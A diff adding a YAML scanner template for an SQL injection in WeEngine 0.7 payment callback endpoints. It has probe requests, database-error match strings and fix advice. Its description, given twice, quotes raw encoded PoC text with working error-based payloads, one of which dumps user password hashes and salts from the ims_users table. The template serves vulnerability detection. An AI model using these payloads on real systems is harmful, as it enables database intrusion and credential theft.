@@ -1,0 +1,91 @@
+Id:
+VulnIde: 'vuln-Tss-3461'
+Name: '微擎 0.7 sql注入漏洞'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/payment/wechat/notify.php?attach[]=1'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/payment/unionpay/notify.php'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】微擎 0.7 sql注入漏洞
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="adapt" /%3E%3Cmeta name="typography" content="classic" /%3E%3Ch2 data-lake-id="90a058870f2b02fae710c459293c1c3d" id="j0qDE"%3E一、漏洞简介%3C/h2%3E%3Ch2 data-lake-id="f801fe5b67dc9b334b42d0b7a5deb9e2" id="sGGj1"%3E二、漏洞影响%3C/h2%3E%3Cp data-lake-id="92095ce5f820a29c95a49754d692e624"%3E微擎 0.7%3C/p%3E%3Ch2 data-lake-id="51b46ca260cee0b48798e48ef4b7cf67" id="D58g0"%3E三、复现过程%3C/h2%3E%3Cp data-lake-id="e34b20e4a27935fd431073c40239721e"%3E%3Cstrong%3E此洞切记不可用sqlmap直接跑，否则会造成网站瘫痪。%3C/strong%3E%3C/p%3E%3Cp data-lake-id="a38606d5f8ae952020fb4e6bac8bdba6"%3E%3Cbr /%3E/%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3Ehttp://www.0-sec.org/payment/wechat/notify.phpattach[]=1'and extractvalue(1, concat(0x5c, (select user()))),'1
+  http://www.0-sec.org/payment/unionpay/notify.php
+  post:
+  reqReserved[]=1'and extractvalue(1, concat(0x5c, (select user()))),'1%3C/pre%3E%3Ch3 data-lake-id="e986021d971183e18e4ec7557d66bda8" id="R5okt"%3E补充：%3C/h3%3E %3Cpre class="brush:bash;toolbar:false"%3E1)AND(EXP(~(SELECT*from(select group_concat(0x7B,uid,0x23,password,0x23,salt,0x23,lastvisit,0x23,lastip,0x7D) from we77.ims_users)a)
+  
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+  【语料来源】xsssql（xsssql/aid-845）
+Solution: |-
+  使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=100845
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 微擎 0.7 sql注入漏洞
+    Description: |
+      【语料描述】微擎 0.7 sql注入漏洞
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="adapt" /%3E%3Cmeta name="typography" content="classic" /%3E%3Ch2 data-lake-id="90a058870f2b02fae710c459293c1c3d" id="j0qDE"%3E一、漏洞简介%3C/h2%3E%3Ch2 data-lake-id="f801fe5b67dc9b334b42d0b7a5deb9e2" id="sGGj1"%3E二、漏洞影响%3C/h2%3E%3Cp data-lake-id="92095ce5f820a29c95a49754d692e624"%3E微擎 0.7%3C/p%3E%3Ch2 data-lake-id="51b46ca260cee0b48798e48ef4b7cf67" id="D58g0"%3E三、复现过程%3C/h2%3E%3Cp data-lake-id="e34b20e4a27935fd431073c40239721e"%3E%3Cstrong%3E此洞切记不可用sqlmap直接跑，否则会造成网站瘫痪。%3C/strong%3E%3C/p%3E%3Cp data-lake-id="a38606d5f8ae952020fb4e6bac8bdba6"%3E%3Cbr /%3E/%3C/p%3E %3Cpre class="brush:bash;toolbar:false"%3Ehttp://www.0-sec.org/payment/wechat/notify.phpattach[]=1'and extractvalue(1, concat(0x5c, (select user()))),'1
+      http://www.0-sec.org/payment/unionpay/notify.php
+      post:
+      reqReserved[]=1'and extractvalue(1, concat(0x5c, (select user()))),'1%3C/pre%3E%3Ch3 data-lake-id="e986021d971183e18e4ec7557d66bda8" id="R5okt"%3E补充：%3C/h3%3E %3Cpre class="brush:bash;toolbar:false"%3E1)AND(EXP(~(SELECT*from(select group_concat(0x7B,uid,0x23,password,0x23,salt,0x23,lastvisit,0x23,lastip,0x7D) from we77.ims_users)a)
+      
+      【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定。
+      【语料来源】xsssql（xsssql/aid-845）
+    Solution: |
+      使用参数化查询/预编译语句，严格过滤拼接输入；最小化数据库账户权限；关闭详细错误回显。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: SQL Injection (xsssql aid-845)
+    Description: |
+      [Corpus] SQL Injection in the component described by the article (aid-845). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Use parameterized queries / prepared statements and strictly validate user input; apply least-privilege DB accounts; disable verbose error output.
+    AffectedProducts: ""
